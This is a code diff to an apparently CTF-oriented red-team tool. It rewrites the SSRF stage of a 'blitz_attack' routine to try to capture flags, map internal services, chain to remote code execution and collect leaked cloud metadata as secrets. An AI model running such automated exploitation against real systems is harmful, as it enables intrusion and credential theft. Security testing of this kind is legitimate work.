@@ -703,29 +703,66 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         except Exception:
             pass
 
-    # If still no RCE, try SSRF chains (with 10s timeout)
+    # If still no RCE, try SMART SSRF (discovers endpoints, chains to flags)
     if not exec_fn:
-        _status("Trying SSRF (10s max)...", "33")
+        _status("Smart SSRF exploitation (30s max)...", "33")
         try:
-            from tools.red.ssrf import scan_for_ssrf
-            ssrf_results = await asyncio.wait_for(
-                scan_for_ssrf(target, port, use_tls), timeout=10)
-            for sr in ssrf_results:
-                if sr.rce_chain:
+            from tools.red.ssrf import smart_ssrf_exploit
+            ssrf_result = await asyncio.wait_for(
+                smart_ssrf_exploit(target, port, use_tls), timeout=30)
+            if ssrf_result.get("vulnerable"):
+                for ev in ssrf_result.get("evidence", []):
                     result["findings"].append({
-                        "title": f"SSRF: {sr.ssrf_type} -> {sr.rce_chain}",
+                        "title": f"SSRF: {ev}",
                         "severity": "critical",
-                        "evidence": sr.evidence[:80],
+                        "evidence": ev[:80],
                     })
-                if sr.cloud_metadata:
+                for svc in ssrf_result.get("internal_services", []):
                     result["findings"].append({
-                        "title": f"Cloud Metadata Leaked: {sr.cloud_metadata.get('provider', 'unknown')}",
-                        "severity": "critical",
-                        "evidence": str(sr.cloud_metadata)[:80],
+                        "title": f"Internal Service: {svc['desc']} ({svc['url']})",
+                        "severity": "high",
+                        "evidence": svc.get("response_preview", "")[:80],
                     })
-                    result["secrets"].append(str(sr.cloud_metadata))
+                if ssrf_result.get("flag"):
+                    result["captured"] = True
+                    result["flag"] = ssrf_result["flag"]
+                    result["findings"].append({
+                        "title": f"FLAG CAPTURED via SSRF: {ssrf_result['flag']}",
+                        "severity": "critical",
+                        "evidence": ssrf_result["flag"],
+                    })
+                if ssrf_result.get("rce_chain"):
+                    result["findings"].append({
+                        "title": f"RCE Chain: {ssrf_result['rce_chain']}",
+                        "severity": "critical",
+                        "evidence": ssrf_result["rce_chain"],
+                    })
         except Exception:
             pass
+
+        # Fallback: also run the basic SSRF scan
+        if not result.get("captured"):
+            _status("Basic SSRF scan (10s max)...", "33")
+            try:
+                from tools.red.ssrf import scan_for_ssrf
+                ssrf_results = await asyncio.wait_for(
+                    scan_for_ssrf(target, port, use_tls), timeout=10)
+                for sr in ssrf_results:
+                    if sr.rce_chain:
+                        result["findings"].append({
+                            "title": f"SSRF: {sr.ssrf_type} -> {sr.rce_chain}",
+                            "severity": "critical",
+                            "evidence": sr.evidence[:80],
+                        })
+                    if sr.cloud_metadata:
+                        result["findings"].append({
+                            "title": f"Cloud Metadata Leaked: {sr.cloud_metadata.get('provider', 'unknown')}",
+                            "severity": "critical",
+                            "evidence": str(sr.cloud_metadata)[:80],
+                        })
+                        result["secrets"].append(str(sr.cloud_metadata))
+            except Exception:
+                pass
 
     # Evolve novel exploits against discovered endpoints
     if not exec_fn and go_endpoints:
